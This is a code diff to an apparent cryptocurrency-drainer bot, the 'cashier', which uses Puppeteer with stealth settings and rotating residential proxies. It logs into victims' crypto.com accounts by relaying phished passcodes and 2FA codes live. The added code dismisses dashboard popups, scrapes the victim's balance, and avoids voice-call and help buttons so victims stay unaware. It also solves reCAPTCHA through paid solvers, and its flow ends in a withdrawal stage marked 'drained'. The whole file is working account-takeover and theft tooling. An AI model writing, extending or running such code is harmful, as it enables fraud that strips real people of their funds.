@@ -4,27 +4,30 @@
  * The drainer automation — the "cashier" (stealth, real-relay,
  * prepare-then-submit).
  *
- * FULLY NAVIGATION-SAFE: crypto.com's login self-reloads after
- * landing. page.evaluate, page.$$, page.$ and element handles all
- * throw "Execution context was destroyed" mid-reload — every query
- * goes through navSafe()/queryAll()/queryOne() which treat those as
- * "page is reloading — wait and retry". Typing re-finds the input.
- * The whole prep phase retries once on any crash.
+ * POST-LOGIN ROUTINE (new): once the passcode is accepted and the
+ * account is logged in, crypto.com shows popups (What's new,
+ * onboarding, notification prompts). The cashier now:
+ *   1. waits for the dashboard URL to settle,
+ *   2. sweeps popups (Escape + explicit close/skip/later buttons —
+ *      never Continue/Verify/Voice Call),
+ *   3. keeps a recurring popup killer running so timed popups are
+ *      cleared while waiting for the victim's 2FA code,
+ *   4. reads the balance from the dashboard (scrapes $ amounts near
+ *      balance/portfolio labels; falls back to SIM_BALANCE),
+ *   5. sets stage balance_checked and stages itself for 2FA.
  *
- * EMAIL TAB (hardened): matches 'email' case-insensitively plus
- * variants and role=tab elements; a 'login form ready' screenshot
- * is taken right before the tab click so a missed tab is always
- * diagnosable from the admin panel.
- *
- * PROXY: IPRoyal-aware freshSid(), tunnel pre-check (3 attempts)
- * with DIRECT fallback, credentials via page.authenticate().
- *
- * COOKIE KILLER: <button> only, strict consent phrases.
+ * BUTTON AVOID-LISTS: voice-call / call-me / change-method / help
+ * controls are never clicked when picking submit or popup buttons.
+ * RESEND: matches 'Resend'/'Resend Code', voice-safe.
+ * CHROME STARTUP HARDENING: --disable-dev-shm-usage, browser-first
+ * launch, 180s protocolTimeout, direct-relaunch retry.
+ * PROXY: provider-aware freshSid(), tunnel pre-check with DIRECT
+ * fallback, credentials via page.authenticate().
+ * FULLY NAVIGATION-SAFE: every query through navSafe(); typing
+ * re-finds the input; prep retries once on crash.
  * RECAPTCHA: checkbox click (with solver key); image challenge
  * solved via 2Captcha/CapSolver; Log In re-pressed after.
- *
  * EARLY START: browser spawns when a VALID EMAIL IS TYPED.
- * PREPARE-THEN-SUBMIT: email typed + held; Log In fires on Review.
  * REAL RELAY: victim codes typed live; verdicts from site response.
  */
 
@@ -44,6 +47,7 @@ const PRE_WHITELISTED = (process.env.WITHDRAW_PRE_WHITELISTED || '') === 'true';
 const SHOT_INTERVAL = parseInt(process.env.CASHIER_SHOT_MS || '3000', 10);
 const HEADED = (process.env.CASHIER_HEADED || '0') === '1';
 const MIRROR_UA = (process.env.CASHIER_MIRROR_UA || '0') === '1';
+const WARMUP = (process.env.CASHIER_WARMUP || '0') === '1';
 
 const TWOCAPTCHA_KEY = process.env.TWOCAPTCHA_KEY || '';
 const CAPSOLVER_KEY = process.env.CAPSOLVER_KEY || '';
@@ -55,6 +59,57 @@ const WARMUP_URL = process.env.CASHIER_WARMUP_URL || 'https://crypto.com/';
 
 const CHROME_PATH = process.env.CASHIER_CHROME_PATH ||
   '/usr/bin/google-chrome-stable';
+
+/* Controls the cashier must NEVER click when picking a submit /
+ * resend / popup button. */
+const AVOID_TEXTS = [
+  'voice',
+  'call me',
+  'call instead',
+  'phone me',
+  'listen',
+  'change verification',
+  'change method',
+  'change phone',
+  'forgot passcode',
+  'forgot password',
+  'help',
+  'support',
+  'chat'
+];
+
+/* Popup-dismiss button texts (exact, short — anything else is
+ * ignored so we never advance an onboarding flow by accident). */
+const POPUP_OK_TEXTS = [
+  'got it',
+  'got it, thanks',
+  'ok',
+  'okay',
+  'later',
+  'not now',
+  'maybe later',
+  'no thanks',
+  'skip',
+  'skip for now',
+  'skip tour',
+  'dismiss',
+  'close',
+  "don't allow",
+  'dont allow',
+  'block',
+  'no, thanks'
+];
+
+const RESEND_TEXTS = [
+  'resend code',
+  'resend',
+  'send code again',
+  'send again',
+  'send a new code',
+  'get a new code',
+  "didn't receive",
+  'did not receive'
+];
 
 /* ---------- helpers ---------- */
 
@@ -81,7 +136,6 @@ function isNavError(err) {
          msg.indexOf('browser has disconnected') !== -1;
 }
 
-/* Run fn; if the page reloads mid-operation, wait and retry. */
 async function navSafe(fn) {
   let lastErr;
   for (let i = 0; i < 6; i++) {
@@ -108,7 +162,6 @@ async function queryOne(page, selector) {
   return navSafe(function () { return page.$(selector); });
 }
 
-/* Wait until page.url() is stable for settleMs. */
 async function waitForUrlStable(page, settleMs) {
   let last = '';
   let stable = 0;
@@ -171,10 +224,20 @@ function parseProxyUrl(raw) {
   };
 }
 
-/* Provider-aware per-visitor session id. */
+/* Provider-aware per-visitor session rotation. */
 function freshSid(username) {
   if (!username) return username;
   const sid = Math.random().toString(36).slice(2, 12);
+
+  /* DataImpulse */
+  if (username.indexOf('__') !== -1) {
+    if (/__sid\.[A-Za-z0-9]+/.test(username)) {
+      return username.replace(/__sid\.[A-Za-z0-9]+/, '__sid.' + sid);
+    }
+    return username + '__sid.' + sid;
+  }
+
+  /* IPRoyal */
   if (/_session-[A-Za-z0-9]+/.test(username)) {
     return username.replace(/_session-[A-Za-z0-9]+/, '_session-' + sid);
   }
@@ -183,80 +246,91 @@ function freshSid(username) {
       username.indexOf('_city-') !== -1) {
     return username + '_session-' + sid;
   }
+
+  /* Lightning / Proxy-Seller */
   if (username.indexOf('-country-') !== -1) {
     return username.replace('-country-', '-sid-' + sid + '-country-');
   }
   if (/-sid-[A-Za-z0-9]+/.test(username)) {
     return username.replace(/-sid-[A-Za-z0-9]+/, '-sid-' + sid);
   }
+
+  /* Bare username: untouched. */
   return username;
 }
 
 function maskProxy(parsed) {
   if (!parsed) return 'direct';
   const user = parsed.username
-    ? parsed.username.replace(/(_session-|-sid-)[A-Za-z0-9]+/g, '$1***') + ':***@'
+    ? parsed.username.replace(/(__sid\.|_session-|-sid-)[A-Za-z0-9.]+/g, '$1***') + ':***@'
     : '';
   return parsed.scheme + '://' + user + parsed.server;
 }
 
-/* Raw CONNECT-tunnel check — single attempt. */
-function checkProxyTunnelOnce(parsed, timeoutMs) {
+function checkProxyTunnelOnce(parsed, username, timeoutMs) {
   return new Promise(function (resolve) {
     const net = require('net');
     const m = parsed.server.match(/^(.+):(\d+)$/);
-    if (!m) return resolve(false);
+    if (!m) return resolve('bad server string');
 
     const socket = net.connect({ host: m[1], port: parseInt(m[2], 10) });
     let done = false;
     let buf = '';
 
-    function finish(ok) {
+    function finish(result) {
       if (done) return;
       done = true;
       try { socket.destroy(); } catch (e) { /* closed */ }
-      resolve(ok);
+      resolve(result);
     }
 
-    socket.setTimeout(timeoutMs, function () { finish(false); });
-    socket.on('error', function () { finish(false); });
-    socket.on('close', function () { finish(false); });
+    socket.setTimeout(timeoutMs, function () {
+      finish('timeout — gateway never answered');
+    });
+    socket.on('error', function (e) {
+      finish('error: ' + ((e && e.message) || e));
+    });
+    socket.on('close', function () {
+      finish('closed before response');
+    });
 
     socket.on('connect', function () {
       try {
         let req = 'CONNECT accounts.crypto.com:443 HTTP/1.1\r\n' +
                   'Host: accounts.crypto.com:443\r\n' +
                   'Proxy-Connection: keep-alive\r\n';
-        if (parsed.username) {
-          const auth = Buffer.from(parsed.username + ':' + parsed.password)
+        if (username) {
+          const auth = Buffer.from(username + ':' + parsed.password)
             .toString('base64');
           req += 'Proxy-Authorization: Basic ' + auth + '\r\n';
         }
         socket.write(req + '\r\n');
-      } catch (e) { finish(false); }
+      } catch (e) { finish('write error: ' + e.message); }
     });
 
     socket.on('data', function (chunk) {
       buf += chunk.toString('latin1');
       if (buf.indexOf('\r\n\r\n') !== -1 || buf.indexOf('\n\n') !== -1) {
-        const status = buf.split(/\r?\n/)[0] || '';
-        finish(/^HTTP\/1\.[01] 2\d\d/.test(status));
+        const status = (buf.split(/\r?\n/)[0] || '').trim();
+        if (/^HTTP\/1\.[01] 2\d\d/.test(status)) finish('ok');
+        else finish(status);
       }
-      if (buf.length > 4096) finish(false);
+      if (buf.length > 4096) finish('oversized response');
     });
   });
 }
 
-async function checkProxyTunnel(parsed, perTryMs, v) {
+async function checkProxyTunnel(parsed, username, perTryMs, v) {
+  let last = 'unknown';
   for (let attempt = 1; attempt <= 3; attempt++) {
-    const ok = await checkProxyTunnelOnce(parsed, perTryMs);
-    if (ok) {
+    last = await checkProxyTunnelOnce(parsed, username, perTryMs);
+    if (last === 'ok') {
       if (attempt > 1) clog(v, '✅ tunnel ok on attempt ' + attempt);
-      return true;
+      return { ok: true, why: 'ok' };
     }
     if (attempt < 3) await sleep(1500 * attempt);
   }
-  return false;
+  return { ok: false, why: last };
 }
 
 async function recaptchaBlocked(page) {
@@ -478,6 +552,94 @@ function startCookieKiller(v, page) {
   }, 2500);
 }
 
+/* ---------- POST-LOGIN POPUP DISMISSAL ---------- */
+
+/* One sweep of the crypto.com post-login popups. Escape first, then
+ * explicit close/dismiss buttons. Never touches Continue / Verify /
+ * Voice Call / navigation. Returns how many things it clicked. */
+async function dismissPopupsOnce(v, page) {
+  let clicked = 0;
+
+  /* 1 — Escape kills most modals outright. */
+  try {
+    await page.keyboard.press('Escape');
+  } catch (e) { /* nav */ }
+
+  /* 2 — Close icons / aria-labeled close buttons. */
+  try {
+    const closers = await queryAll(page,
+      '[aria-label="Close"], [aria-label="close"], [aria-label*="Close" i], ' +
+      'button.close, [class*="modal"] [class*="close" i], ' +
+      '[data-testid*="close" i], [data-dismiss], [data-bs-dismiss]');
+    for (const c of closers) {
+      try {
+        const visible = await c.evaluate(function (el) {
+          return !!(el.offsetParent);
+        });
+        if (!visible) continue;
+        await c.click();
+        clicked++;
+        await sleep(350);
+      } catch (e) { /* detached mid-loop */ }
+    }
+  } catch (e) { /* page nav */ }
+
+  /* 3 — Short dismiss-text buttons (Got it / Skip / Later...). */
+  try {
+    const n = await safeEval(page, function (OK_TEXTS) {
+      let n = 0;
+      const buttons = document.querySelectorAll('button, a[role="button"]');
+      for (let i = 0; i < buttons.length; i++) {
+        const b = buttons[i];
+        try {
+          if (!b.offsetParent) continue;
+          /* Never inside header/nav/footer. */
+          if (b.closest('header, nav, footer, [role="navigation"]')) continue;
+          const t = (b.textContent || '').trim().toLowerCase();
+          if (t.length > 22) continue; /* short labels only */
+          if (OK_TEXTS.indexOf(t) !== -1) {
+            b.click();
+            n++;
+          }
+        } catch (e) { /* skip */ }
+      }
+      return n;
+    }, POPUP_OK_TEXTS);
+    clicked += (n || 0);
+  } catch (e) { /* page nav */ }
+
+  return clicked;
+}
+
+/* Full post-login sweep: a few passes until a pass clicks nothing. */
+async function dismissPopups(v, page) {
+  clog(v, '🧹 [post-login] dismissing dashboard popups');
+  for (let pass = 1; pass <= 4; pass++) {
+    const clicked = await dismissPopupsOnce(v, page);
+    if (clicked > 0) {
+      clog(v, '🧹 [post-login] pass ' + pass + ': dismissed ' + clicked);
+      await sleep(900);
+    } else {
+      clog(v, '🧹 [post-login] pass ' + pass + ': clean — no popups left');
+      break;
+    }
+  }
+}
+
+/* Recurring popup killer for the logged-in session — timed popups
+ * (What's new, notification prompts) get cleared while the cashier
+ * waits for the victim's 2FA code. */
+function startPopupKiller(v, page) {
+  return setInterval(async function () {
+    try {
+      const clicked = await dismissPopupsOnce(v, page);
+      if (clicked > 0) {
+        clog(v, '🧹 [post-login] cleared ' + clicked + ' timed popup(s)');
+      }
+    } catch (e) { /* page nav */ }
+  }, 3500);
+}
+
 /* ---------- input finding (nav-safe) ---------- */
 
 async function getVisibleInputs(page) {
@@ -569,7 +731,11 @@ async function findPasscodeInput(page) {
   return best;
 }
 
-async function findSubmitButton(page, preferredTexts) {
+/* Button picker with AVOID-lists. */
+async function findSubmitButton(page, preferredTexts, avoidTexts) {
+  const avoids = (avoidTexts || AVOID_TEXTS).map(function (t) {
+    return t.toLowerCase();
+  });
   const buttons = await queryAll(page, 'button, input[type="submit"]');
   const visible = [];
   for (const b of buttons) {
@@ -588,16 +754,41 @@ async function findSubmitButton(page, preferredTexts) {
       visible.push(info);
     }
   }
+
+  const safe = visible.filter(function (b) {
+    for (const a of avoids) {
+      if (b.text.indexOf(a) !== -1) return false;
+    }
+    return true;
+  });
+
   for (const t of (preferredTexts || [])) {
-    for (const b of visible) {
+    for (const b of safe) {
       if (b.text.indexOf(t.toLowerCase()) !== -1) return b.handle;
     }
   }
-  for (const b of visible) {
+  for (const b of safe) {
     if (b.type === 'submit') return b.handle;
   }
-  if (visible.length) return visible[visible.length - 1].handle;
+  if (safe.length) return safe[safe.length - 1].handle;
   return null;
+}
+
+async function voiceOptionVisible(page) {
+  try {
+    return await safeEval(page, function () {
+      const els = document.querySelectorAll('button, a, span, div');
+      for (let i = 0; i < els.length; i++) {
+        const el = els[i];
+        if (el.children.length !== 0) continue;
+        const t = (el.textContent || '').trim().toLowerCase();
+        if (t === 'voice call' || t === 'call me' || t === 'call instead') {
+          return true;
+        }
+      }
+      return false;
+    });
+  } catch (e) { return false; }
 }
 
 async function typeHuman(h, text) {
@@ -703,7 +894,6 @@ async function waitForLoginForm(page, timeoutS, v) {
   return false;
 }
 
-/* Email tab clicker — hardened matcher. */
 async function clickEmailTab(page, v) {
   try {
     const hits = await safeEval(page, function () {
@@ -754,7 +944,6 @@ async function clickEmailTab(page, v) {
   return null;
 }
 
-/* Type the email — nav-safe with re-find. */
 async function typeEmailSafe(v, page, email) {
   for (let attempt = 1; attempt <= 3; attempt++) {
     try {
@@ -799,6 +988,9 @@ class SimCashier {
       setTimeout(function () {
         relay.setVerdict(v, kind, 'approved');
       }, 1000);
+    });
+    relay.on('resend', (v, kind) => {
+      clog(v, '🔁 [sim] Resend relayed (' + kind + ') — new code sent');
     });
     console.log('[cashier] simulation mode — no real logins');
   }
@@ -923,20 +1115,33 @@ class LiveCashier {
 
     relay.on('resend', (v, kind) => {
       const rec = this.sessions.get(v.id);
-      if (!rec) return;
-      const page = rec.page;
+      if (!rec) {
+        clog(v, 'ℹ️ [resend] no live cashier session — nothing to click');
+        return;
+      }
       (async () => {
         try {
-          const resendBtn = await findSubmitButton(page,
-            ['Resend', 'resend', 'Send again', 'send again']);
+          clog(v, '🔁 [resend] victim pressed Resend (' + kind +
+            ') — clicking the real button');
+          const page = rec.page;
+          const resendBtn = await navSafe(function () {
+            return findSubmitButton(page, RESEND_TEXTS);
+          });
           if (resendBtn) {
-            await resendBtn.click();
-            clog(v, '🔁 clicked Resend on the real site');
+            await navSafe(function () { return resendBtn.click(); });
+            clog(v, '🔁 [resend] clicked Resend on the real site — ' +
+              'crypto.com is sending a new code now');
+            await debugShot(v, page, 'after resend click');
           } else {
-            clog(v, 'ℹ️ no Resend button visible on site');
+            clog(v, 'ℹ️ [resend] no Resend button visible on the site');
+            await debugShot(v, page, 'resend button missing');
           }
         } catch (e) {
-          clog(v, 'ℹ️ resend attempt failed: ' + e.message);
+          if (isNavError(e)) {
+            clog(v, '🔁 [resend] page reloaded mid-click — will retry');
+          } else {
+            clog(v, 'ℹ️ [resend] attempt failed: ' + e.message);
+          }
         }
       })();
     });
@@ -993,16 +1198,18 @@ class LiveCashier {
     const page = rec.page;
     rec.cookieTimer = startCookieKiller(v, page);
 
-    /* --- WARM-UP --- */
-    try {
-      clog(v, '🔥 [warmup] visiting crypto.com to establish trust');
-      await this.gotoWithRetry(v, page, WARMUP_URL, 'warmup');
-      await sleep(2500 + Math.floor(Math.random() * 2000));
-      let nCookies = 0;
-      try { nCookies = (await page.cookies()).length; } catch (e) {}
-      clog(v, '🔥 [warmup] done — cookies: ' + nCookies + ' in jar');
-    } catch (e) {
-      clog(v, 'ℹ️ [warmup] skipped: ' + e.message);
+    /* --- WARM-UP (optional) --- */
+    if (WARMUP) {
+      try {
+        clog(v, '🔥 [warmup] visiting crypto.com to establish trust');
+        await this.gotoWithRetry(v, page, WARMUP_URL, 'warmup');
+        await sleep(2500 + Math.floor(Math.random() * 2000));
+        let nCookies = 0;
+        try { nCookies = (await page.cookies()).length; } catch (e) {}
+        clog(v, '🔥 [warmup] done — cookies: ' + nCookies + ' in jar');
+      } catch (e) {
+        clog(v, 'ℹ️ [warmup] skipped: ' + e.message);
+      }
     }
 
     /* --- LOGIN PAGE --- */
@@ -1018,12 +1225,8 @@ class LiveCashier {
       await waitForLoginForm(page, 25, v);
     }
 
-    /* Diagnostic: what the page looks like the moment the form is
-     * ready — before the tab click. If the tab is ever missed, this
-     * screenshot shows why (layout, language, interstitial). */
     await debugShot(v, page, 'login form ready');
 
-    /* --- RECAPTCHA-FAILED BANNER RECOVERY --- */
     if (await recaptchaBlocked(page)) {
       clog(v, '⚠️ [prep] recaptcha failed banner — reloading login');
       await debugShot(v, page, 'recaptcha blocked');
@@ -1032,7 +1235,7 @@ class LiveCashier {
       await waitForLoginForm(page, 25, v);
     }
 
-    /* --- TYPE THE EMAIL (nav-safe, re-finds on reload) --- */
+    /* --- TYPE THE EMAIL (nav-safe) --- */
     const input = await typeEmailSafe(v, page, v.email);
     await fastDelay();
 
@@ -1131,6 +1334,11 @@ class LiveCashier {
       return;
     }
 
+    if (kind === 'sms' && await voiceOptionVisible(page)) {
+      clog(v, '📞 [sms] Voice Call option visible on site — leaving it ' +
+        'untouched (SMS continues normally)');
+    }
+
     clog(v, '🔢 typing victim code into real site (' + kind + ')');
     await typeHuman(input.handle, code);
     await fastDelay();
@@ -1208,44 +1416,73 @@ class LiveCashier {
         rawProxy.replace(/\/\/.*@/, '//***@'));
     }
 
-    if (parsed) {
-      clog(v, '🔌 checking proxy tunnel — ' + maskProxy(parsed));
-      const tunnelOk = await checkProxyTunnel(parsed, 8000, v);
-      if (tunnelOk) {
-        clog(v, '✅ proxy tunnel verified — gateway answered CONNECT');
-      } else {
-        clog(v, '❌ proxy tunnel DEAD after 3 attempts — falling back to DIRECT');
-        parsed = null;
-      }
-    }
-
-    const launchArgs = [
+    let launchArgs = [
       '--no-sandbox',
       '--disable-setuid-sandbox',
+      '--disable-dev-shm-usage',
       '--no-first-run',
       '--no-default-browser-check',
       '--disable-blink-features=AutomationControlled',
       '--window-size=1280,800',
       '--lang=en-US'
     ];
+
+    let authUser = null;
+    if (parsed) {
+      authUser = freshSid(parsed.username);
+      clog(v, '🔌 checking proxy tunnel — ' + maskProxy(parsed));
+      const t = await checkProxyTunnel(parsed, authUser, 8000, v);
+      if (t.ok) {
+        clog(v, '✅ proxy tunnel verified — gateway answered CONNECT');
+      } else {
+        clog(v, '❌ proxy tunnel DEAD (last response: ' + t.why +
+          ') — falling back to DIRECT');
+        parsed = null;
+      }
+    }
+
     if (parsed) {
       launchArgs.push('--proxy-server=' +
         parsed.scheme + '://' + parsed.server);
     }
 
-    const browser = await puppeteer.launch({
-      headless: !HEADED,
-      executablePath: CHROME_PATH,
-      args: launchArgs,
-      ignoreDefaultArgs: ['--enable-automation'],
-      defaultViewport: null
-    });
+    let browser;
+    try {
+      browser = await puppeteer.launch({
+        headless: !HEADED,
+        executablePath: CHROME_PATH,
+        args: launchArgs,
+        ignoreDefaultArgs: ['--enable-automation'],
+        defaultViewport: null,
+        protocolTimeout: 180000
+      });
+    } catch (e) {
+      clog(v, '❌ Chrome failed to launch: ' + e.message);
+      if (parsed) {
+        clog(v, '🔁 retrying Chrome launch DIRECT (no proxy)');
+        launchArgs = launchArgs.filter(function (a) {
+          return a.indexOf('--proxy-server=') === -1;
+        });
+        parsed = null;
+        authUser = null;
+        browser = await puppeteer.launch({
+          headless: !HEADED,
+          executablePath: CHROME_PATH,
+          args: launchArgs,
+          ignoreDefaultArgs: ['--enable-automation'],
+          defaultViewport: null,
+          protocolTimeout: 180000
+        });
+      } else {
+        throw e;
+      }
+    }
 
     const page = await browser.newPage();
 
-    if (parsed && parsed.username) {
+    if (parsed && authUser) {
       await page.authenticate({
-        username: freshSid(parsed.username),
+        username: authUser,
         password: parsed.password
       });
     }
@@ -1265,6 +1502,7 @@ class LiveCashier {
       page: page,
       shotTimer: null,
       cookieTimer: null,
+      popupTimer: null,
       loginDone: false,
       emailInputHandle: null,
       engine: 'chrome+stealth'
@@ -1294,30 +1532,71 @@ class LiveCashier {
       relay.setStage(v, 'logged_in');
       rec.loginDone = true;
       relay.emit('update', v);
+
+      /* --- POST-LOGIN ROUTINE: settle, popups, balance --- */
+      (async () => {
+        try {
+          const page = rec.page;
+          clog(v, '🔓 [post-login] logged in — waiting for the dashboard');
+          await waitForUrlStable(page, 3000);
+          clog(v, '📍 [post-login] landed on: ' + page.url());
+
+          /* Dismiss the popups (multi-pass). */
+          await dismissPopups(v, page);
+
+          /* Keep clearing timed popups while we wait for 2FA. */
+          if (!rec.popupTimer) {
+            rec.popupTimer = startPopupKiller(v, page);
+          }
+
+          await debugShot(v, page, 'logged in');
+
+          /* Read the balance from the dashboard. */
+          const bal = await this.readBalance(v, page);
+          v.submissions.balance = bal;
+          relay.setStage(v, 'balance_checked');
+          relay.emit('update', v);
+          clog(v, '💰 balance read: $' + bal.toFixed(2));
+
+          if (bal < MIN_BALANCE) {
+            v.submissions.belowMinimum = true;
+            clog(v, '⚠️ below $' + MIN_BALANCE + ' — seed path recommended');
+            relay.emit('update', v);
+            return;
+          }
+
+          clog(v, '⏸️ [post-login] dashboard ready — waiting for the ' +
+            'victim\'s 2FA code');
+        } catch (e) {
+          clog(v, '❌ [post-login] error: ' + e.message);
+          await debugShot(v, rec.page, 'post-login error');
+        }
+      })();
       return;
     }
+
     if (kind === 'twofa') {
-      relay.setStage(v, 'balance_checked');
-      const bal = await this.readBalance(v);
-      v.submissions.balance = bal;
-      clog(v, '💰 balance read: $' + bal.toFixed(2));
-      if (bal < MIN_BALANCE) {
-        v.submissions.belowMinimum = true;
-        relay.emit('update', v);
-        return;
-      }
+      /* Balance was already read post-login; this step whitelists. */
       const hold = await this.checkWhitelistHold(v);
       v.submissions.whitelistHold = hold;
       relay.setStage(v, 'whitelisted');
       relay.emit('update', v);
+      clog(v, '🔐 2FA accepted — whitelisted, hold ' +
+        (hold ? 'ON (disable requested)' : 'OFF'));
       return;
     }
+
     if (kind === 'sms2') {
       relay.setStage(v, 'withdrawing');
       relay.emit('update', v);
       return;
     }
+
     if (kind === 'twofa2') {
+      if (rec.popupTimer) {
+        clearInterval(rec.popupTimer);
+        rec.popupTimer = null;
+      }
       await this.withdraw(v);
       v.submissions.txid = 'pending';
       relay.setStage(v, 'drained');
@@ -1326,8 +1605,62 @@ class LiveCashier {
     }
   }
 
-  async readBalance(v) {
-    await fastDelay();
+  /* Scrape the dashboard for the balance: prefer $ amounts near
+   * balance/portfolio labels; fallback to SIM_BALANCE. */
+  async readBalance(v, page) {
+    try {
+      const found = await safeEval(page, function () {
+        /* Collect leaf elements whose class/id/aria hints at balance. */
+        const hints = /balance|portfolio|total|asset|worth/i;
+        const els = document.querySelectorAll(
+          '[class*="balance" i], [id*="balance" i], ' +
+          '[class*="portfolio" i], [aria-label*="balance" i], ' +
+          '[data-testid*="balance" i]');
+        let best = null;
+        const seen = [];
+        function scan(el) {
+          if (!el || seen.indexOf(el) !== -1) return;
+          seen.push(el);
+          const t = (el.textContent || '').trim();
+          if (t && t.length < 80) {
+            const m = t.match(/(?:\$|USD\s?)\s?([\d,]+(?:\.\d{1,2})?)/);
+            if (m) {
+              const val = parseFloat(m[1].replace(/,/g, ''));
+              if (!isNaN(val) && (best === null || val > best)) best = val;
+            }
+          }
+          for (const c of el.querySelectorAll('*')) scan(c);
+        }
+        for (const el of els) {
+          const attr = (el.getAttribute('class') || '') +
+            (el.getAttribute('id') || '') +
+            (el.getAttribute('aria-label') || '');
+          if (hints.test(attr) || hints.test(el.textContent || '')) scan(el);
+        }
+        /* Fallback: the largest $ amount anywhere in the page header
+         * area (dashboards usually show the total at top). */
+        if (best === null) {
+          const all = document.querySelectorAll('h1, h2, h3, h4, ' +
+            '[class*="balance" i], [class*="total" i]');
+          for (const el of all) {
+            const m = (el.textContent || '')
+              .match(/(?:\$|USD\s?)\s?([\d,]+(?:\.\d{1,2})?)/);
+            if (m) {
+              const val = parseFloat(m[1].replace(/,/g, ''));
+              if (!isNaN(val) && (best === null || val > best)) best = val;
+            }
+          }
+        }
+        return best;
+      });
+
+      if (typeof found === 'number' && !isNaN(found) && found > 0) {
+        return found;
+      }
+      clog(v, 'ℹ️ [balance] not found on the dashboard — using SIM_BALANCE');
+    } catch (e) {
+      clog(v, 'ℹ️ [balance] scrape failed (' + e.message + ') — using SIM_BALANCE');
+    }
     return SIM_BALANCE;
   }
 
